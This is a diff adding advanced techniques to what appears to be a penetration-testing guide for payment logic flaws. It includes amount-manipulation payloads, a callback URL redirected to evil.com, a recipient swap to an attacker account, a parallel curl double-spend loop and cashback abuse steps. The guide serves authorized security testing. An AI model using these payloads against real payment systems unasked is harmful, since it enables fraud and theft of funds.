@@ -108,3 +108,98 @@ For each, record: HTTP status, response body, and whether the balance actually c
 3. Check if a failed transaction can be retried with the same reference ID.
 4. Test if modifying the transaction status field in the request body changes the outcome: `{"status": "completed"}`.
 5. If webhooks or callbacks confirm transactions, test callback replay and callback URL manipulation.
+
+## Advanced Techniques
+
+### Extended amount manipulation payloads
+
+| Payload | Purpose | Expected vulnerable behavior |
+|---|---|---|
+| `{"amount": -100}` | Negative amount | Credits sender instead of debiting |
+| `{"amount": 0}` | Zero amount | Creates phantom transaction or bypasses minimum |
+| `{"amount": 0.001}` | Sub-unit precision | Rounds to 0 but transaction processes |
+| `{"amount": 0.0000001}` | Extreme precision | Floating-point truncation to 0 |
+| `{"amount": 99999999999}` | Large integer | Overflow or underflow on 32-bit systems |
+| `{"amount": 9223372036854775807}` | Int64 max | Signed integer overflow |
+| `{"amount": 9223372036854775808}` | Int64 max + 1 | Wraps to negative on signed int |
+| `{"amount": "0e1"}` | PHP type juggling | Evaluates to 0 in loose comparison |
+| `{"amount": "1e10"}` | Scientific notation | Bypasses regex validation, processes as 10 billion |
+| `{"amount": "0x64"}` | Hex notation | May parse as 100 in some languages |
+| `{"amount": "100\u0000"}` | Null byte | Truncates validation but full value used |
+| `{"amount": ""}` | Empty string | Type coercion to 0 |
+| `{"amount": true}` | Boolean | Coerces to 1 in some languages |
+| `{"amount": [100]}` | Array | Type confusion |
+| `{"amount": {"value": 100}}` | Object | Nested value bypass |
+
+### Callback/webhook forgery
+
+When the payment flow uses server-to-server callbacks to confirm transactions:
+
+1. **Callback URL injection**: Replace the callback URL with an attacker-controlled endpoint:
+   ```json
+   {"callback_url": "https://evil.com/callback", "amount": 100}
+   ```
+2. **Callback replay**: Capture a successful callback, replay it for a different transaction.
+3. **Callback signature bypass**: If HMAC-signed, test with empty signature, `signature=`, or truncated hash.
+4. **Callback race**: Send the callback before the payment gateway does — if the app processes whichever arrives first.
+5. **Callback parameter tampering**: Modify amount, status, or transaction_id in the callback body.
+6. **HTTP vs HTTPS downgrade**: Change `callback_url` from HTTPS to HTTP to intercept the notification.
+
+### Mid-flow parameter swap
+
+For multi-step payment flows (init → confirm → complete):
+
+```
+Step 1: POST /payment/init   {"amount": 10, "recipient": "merchant_A"}  → token: abc123
+Step 2: POST /payment/confirm {"token": "abc123", "amount": 10000, "recipient": "attacker_account"}
+```
+
+Test changing each parameter between steps:
+- Amount increase between init and confirm
+- Recipient swap between init and confirm  
+- Currency change between init and confirm
+- Fee removal between init and confirm
+
+### Race condition patterns
+
+```bash
+# Parallel transfer to exceed balance (Account A has balance 1000)
+for i in $(seq 1 5); do
+  curl -sS --proxy http://127.0.0.1:8788 \
+    --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+    -X POST "https://TARGET/api/payment/transfer" \
+    -H "Authorization: Bearer TOKEN_A" \
+    -H "Content-Type: application/json" \
+    -d '{"amount": 500, "recipient": "ACCOUNT_B"}' &
+done
+wait
+# Check: Did multiple 500-unit transfers succeed on a 1000-unit balance?
+```
+
+Race condition targets:
+- Balance deduction (double-spend)
+- Coupon/voucher redemption (double-use)
+- Reward/cashback credit (double-credit)
+- Refund processing (double-refund)
+
+### Cashback and reward manipulation
+
+1. Test if cashback percentage is client-controlled: `{"cashback_percent": 100}`.
+2. Test if reward points can be assigned to a different account.
+3. Test if completing and immediately canceling a purchase still grants cashback.
+4. Test minimum purchase threshold bypass: pay exactly the threshold amount, get cashback, then partial refund below threshold.
+
+### Severity assessment
+
+| Finding | Severity | Condition |
+|---|---|---|
+| Negative amount credits sender | Critical | Actual balance increase confirmed |
+| Race condition double-spend | Critical | Balance goes negative or duplicate transfer succeeds |
+| Mid-flow amount increase | Critical | Higher amount charged to victim/merchant |
+| Callback forgery accepted | Critical | Attacker confirms arbitrary transactions |
+| Self-transfer balance inflation | Critical | Balance increases via self-transfer loop |
+| Fee override to zero | High | Service fees bypassed entirely |
+| Integer overflow changes amount | High | Transaction processed with incorrect amount |
+| Decimal precision rounding abuse | Medium | Exploitable for salami-slicing at scale |
+| Type coercion changes behavior | Medium | Different amount processed than displayed |
+| Zero-amount transaction created | Low | No financial impact but state pollution |
